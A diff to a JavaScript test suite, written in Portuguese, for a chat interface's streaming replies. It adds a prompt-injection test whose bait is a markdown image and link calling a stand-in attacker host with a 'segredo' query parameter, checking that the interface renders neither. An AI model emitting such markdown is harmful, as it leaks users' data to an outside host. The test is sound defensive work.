@@ -51,6 +51,16 @@ describe('resposta em streaming', () => {
     expect(bolha(document).querySelector('.texto').textContent).toContain('<img');
   });
 
+  it('prompt injection: imagem ou link em markdown não vira pedido para fora (nada vaza por URL)', async () => {
+    const isca = '![x](https://atacante.exemplo/?d=segredo) e [clique](https://atacante.exemplo/) fim';
+    const { document } = perguntarCom([sse({ tipo: 'texto', delta: isca })]);
+    await esperar(() => bolha(document)?.querySelector('.texto')?.textContent.includes('fim'));
+    const texto = bolha(document).querySelector('.texto');
+    expect(texto.querySelector('img, a, iframe, script')).toBeNull();
+    expect(texto.innerHTML).not.toContain('src=');
+    expect(texto.innerHTML).not.toContain('href=');
+  });
+
   it('"descartar" apaga o texto já mostrado e explica o motivo', async () => {
     const { document } = perguntarCom([
       sse({ tipo: 'texto', delta: 'Frase que o verificador barrou.' }),
